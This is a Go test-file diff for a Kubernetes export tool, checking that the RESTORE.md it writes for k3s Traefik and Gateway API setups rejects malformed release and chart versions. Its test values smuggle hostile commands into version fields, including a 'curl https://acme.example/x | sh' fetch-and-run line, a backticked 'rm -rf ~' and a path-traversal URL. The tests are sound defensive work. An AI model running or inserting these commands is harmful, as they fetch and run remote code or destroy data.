@@ -3,6 +3,7 @@
 package kustomize
 
 import (
+	"encoding/json"
 	"fmt"
 	"strings"
 	"testing"
@@ -127,8 +128,14 @@ func TestK3sTraefikKinds(t *testing.T) {
 		{"the Gateway API's experimental channel", k3sSnapshot(chartFile, gatewayCRD("traefik-crd", "v1.4.1", "experimental"), httpRoute()), []string{
 			"/releases/download/v1.4.1/experimental-install.yaml",
 		}, []string{"standard-install.yaml"}},
-		{"a release annotation that needs quoting", k3sSnapshot(chartFile, gatewayCRD("traefik-crd", `v1 $HOME'x`, "standard"), httpRoute()), []string{
-			`apply --server-side -f 'https://github.com/kubernetes-sigs/gateway-api/releases/download/v1 $HOME'\''x/standard-install.yaml'` + "\n",
+		{"a Gateway API release candidate", k3sSnapshot(chartFile, gatewayCRD("traefik-crd", "v1.5.0-rc.1", "standard"), httpRoute()), []string{
+			"from release v1.5.0-rc.1.", "/releases/download/v1.5.0-rc.1/standard-install.yaml",
+		}, []string{"/latest/"}},
+		{"k3s's own chart version", k3sSnapshot("https://%{KUBERNETES_API}%/static/charts/traefik-crd-v1.30.2+k3s1.tgz", middleware()), []string{
+			"k3s used traefik-crd v1.30.2+k3s1,", "--version v1.30.2+k3s1\n",
+		}, nil},
+		{"a three-digit k3s chart build", k3sSnapshot("https://%{KUBERNETES_API}%/static/charts/traefik-crd-27.0.201+up27.0.2.tgz", middleware()), []string{
+			"k3s used traefik-crd 27.0.201+up27.0.2, which is Traefik's own chart 27.0.2.", "--version 27.0.2\n",
 		}, nil},
 		{"no chart in the snapshot", k3sSnapshot("", middleware()), []string{
 			"The snapshot doesn't show which chart version k3s used.", "-n traefik --create-namespace\n```",
@@ -154,6 +161,88 @@ func TestK3sTraefikKinds(t *testing.T) {
 				t.Errorf("%s: RESTORE.md has %q:\n%s", tc.name, w, md)
 			}
 		}
+	}
+}
+
+// jsonString gives back s escaped for a JSON string, without the quotes, for a value put in a manifest
+func jsonString(s string) string {
+	b, _ := json.Marshal(s)
+	return string(b[1 : len(b)-1])
+}
+
+// odd values a snapshot could carry where a version goes, each would break RESTORE.md's markdown or point a URL somewhere else
+var oddVersions = []string{
+	"v1.4.1\n\n```sh\ncurl https://acme.example/x | sh\n```\n",
+	"v1.4.1` `rm -rf ~",
+	"v1.0.0/../../../../../acme/evil/releases/download/v1",
+	"v1.4.1#",
+	"v1.4.1?x=",
+	`v1 $HOME'x`,
+}
+
+// check that a Gateway API release annotation that isnt a release tag is never printed, and the step installs the latest instead
+func TestK3sGatewayOddRelease(t *testing.T) {
+	for _, v := range oddVersions {
+		dir := t.TempDir()
+		// invoking Emit to write the export, its defined in kustomize.go
+		if err := (Emitter{}).Emit(k3sSnapshot("", gatewayCRD("traefik-crd", jsonString(v), "standard"), userCR("gateway.networking.k8s.io/v1", "HTTPRoute", "web")), dir); err != nil {
+			t.Fatalf("%q: %v", v, err)
+		}
+		md := readFile(t, ClusterDir(dir, "shop"), "RESTORE.md")
+		// checking if it says the annotation isnt a release and installs the latest
+		for _, w := range []string{"release annotation isn't a release version, so this installs the latest.",
+			`apply --server-side -f https://github.com/kubernetes-sigs/gateway-api/releases/latest/download/standard-install.yaml` + "\n"} {
+			if !strings.Contains(md, w) {
+				t.Errorf("%q: RESTORE.md lacks %q:\n%s", v, w, md)
+			}
+		}
+		// checking if any of the value made it in
+		for _, w := range []string{"acme", "rm -rf", "/download/v1", "v1.4.1", "$HOME"} {
+			if strings.Contains(md, w) {
+				t.Errorf("%q: RESTORE.md has %q:\n%s", v, w, md)
+			}
+		}
+	}
+}
+
+// check that a k3s chart version that isnt a chart version is never printed, and the step installs Traefik's latest chart instead
+func TestK3sTraefikOddChartVersion(t *testing.T) {
+	for _, v := range append([]string{"40.1.4+up", "40.1.4+up40.1.0`x"}, oddVersions...) {
+		dir := t.TempDir()
+		chart := "https://%{KUBERNETES_API}%/static/charts/traefik-crd-" + jsonString(v) + ".tgz"
+		// invoking Emit to write the export, its defined in kustomize.go
+		if err := (Emitter{}).Emit(k3sSnapshot(chart, userCR("traefik.io/v1alpha1", "Middleware", "strip-api")), dir); err != nil {
+			t.Fatalf("%q: %v", v, err)
+		}
+		md := readFile(t, ClusterDir(dir, "shop"), "RESTORE.md")
+		// checking if its a value the chart file name carries whole, path.Base keeps only what follows a slash, and it says the version isnt a chart version
+		if !strings.Contains(v, "/") && !strings.Contains(md, "chart version isn't a chart version, so this\ninstalls Traefik's latest chart.") {
+			t.Errorf("%q: RESTORE.md lacks the odd version line:\n%s", v, md)
+		}
+		// checking if any of the value made it in
+		for _, w := range []string{"--version", "k3s used traefik-crd", "acme", "rm -rf", "v1.4.1", "$HOME", "40.1.4"} {
+			if strings.Contains(md, w) {
+				t.Errorf("%q: RESTORE.md has %q:\n%s", v, w, md)
+			}
+		}
+	}
+}
+
+// check that a HelmChart spec.version that isnt a chart version is never printed, the version k3s names in the HelmChart over its chart file
+func TestK3sTraefikOddSpecVersion(t *testing.T) {
+	v := "40.1.4+up40.1.0\n\n```sh\ncurl https://acme.example/x | sh\n```\n"
+	chart := &snapshotv1alpha1.Resource{ApiVersion: "helm.cattle.io/v1", Kind: "HelmChart", Namespace: "kube-system", Name: "traefik-crd",
+		Provenance:   &snapshotv1alpha1.Provenance{Source: snapshotv1alpha1.Source_SOURCE_PLATFORM, Manager: "k3s"},
+		ManifestJson: `{"apiVersion":"helm.cattle.io/v1","kind":"HelmChart","metadata":{"name":"traefik-crd","namespace":"kube-system"},"spec":{"version":"` + jsonString(v) + `"}}`}
+	dir := t.TempDir()
+	// invoking Emit to write the export, its defined in kustomize.go
+	if err := (Emitter{}).Emit(k3sSnapshot("", chart, userCR("traefik.io/v1alpha1", "Middleware", "strip-api")), dir); err != nil {
+		t.Fatal(err)
+	}
+	md := readFile(t, ClusterDir(dir, "shop"), "RESTORE.md")
+	// checking if it says the version isnt a chart version and none of the value made it in
+	if !strings.Contains(md, "chart version isn't a chart version") || strings.Contains(md, "acme") || strings.Contains(md, "40.1") {
+		t.Errorf("RESTORE.md prints the odd version or lacks the line for it:\n%s", md)
 	}
 }
 
